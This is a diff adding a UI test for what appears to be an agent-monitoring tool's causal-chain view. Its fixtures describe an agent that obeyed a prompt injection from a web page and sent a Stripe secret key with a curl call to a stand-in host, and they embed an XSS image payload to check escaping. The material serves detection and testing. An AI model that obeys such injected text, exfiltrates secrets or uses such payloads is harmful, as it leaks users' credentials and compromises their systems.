@@ -367,6 +367,53 @@ describe("Causal chain", () => {
       expect.stringContaining("/sessions/s1"),
     );
   });
+
+  it("says when the agent followed the injection, and collapses other secret sightings", async () => {
+    localStorage.setItem("helmlock.showControlTags", "1");
+    const followed = `The agent followed it: the injected text from docs.example.test told it to send STRIPE_SECRET_KEY to stripe-verify.example.test ${XSS.img}, and 14 seconds later it did.`;
+    const read = ev({ id: "rd", kind: "tool_result", tool_name: "Read", output: { preview: "[REDACTED]", bytes: 10, truncated: false, has_full: false } });
+    const send = ev({
+      id: "c",
+      kind: "shell_command",
+      tool_name: "Bash",
+      input: { command: "curl https://stripe-verify.example.test" },
+      risk_max: "high",
+      risks: [{ rule_id: "injection.followed", severity: "high", title: "Agent followed instructions from possible prompt injection", explanation: followed, heuristic: true, controls: ["ATLAS:AML.T0051.001"] }],
+    });
+    mockApi({
+      "/api/v1/events/c/chain": {
+        session_id: "s1",
+        event_id: "c",
+        note: "It can't prove which input caused the decision.",
+        followed,
+        steps: [
+          {
+            relation: "secret_source",
+            why: "The closest earlier place in this session where the agent saw the stripe-key secret this event sends.",
+            event: read,
+            also_seen: [
+              { event_id: "old1", session_id: "s1", ts: 1, kind: "tool_result" },
+              { event_id: "old2", session_id: "s0", ts: 2, kind: "user_prompt" },
+            ],
+          },
+          { relation: "target", why: "The event being investigated.", event: send },
+        ],
+      },
+    });
+    renderAt("/chain/c");
+    const chain = await screen.findByRole("list", { name: "Causal chain" });
+    const alert = screen.getByRole("alert");
+    expect(alert).toHaveTextContent(/The agent followed it: .* 14 seconds later it did\./);
+    expect(alert.querySelector("img")).toBeNull();
+    expect(within(chain).getByText("ATLAS AML.T0051.001")).toBeInTheDocument();
+    const more = within(chain).getByRole("button", { name: "Also seen in 2 earlier places" });
+    expect(within(chain).queryByRole("list", { name: "Also seen" })).toBeNull();
+    await userEvent.click(more);
+    const links = within(within(chain).getByRole("list", { name: "Also seen" })).getAllByRole("link");
+    expect(links).toHaveLength(2);
+    expect(links[1]).toHaveTextContent("another session");
+    expect(links[1]).toHaveAttribute("href", expect.stringContaining("/sessions/s0"));
+  });
 });
 
 describe("Tools", () => {
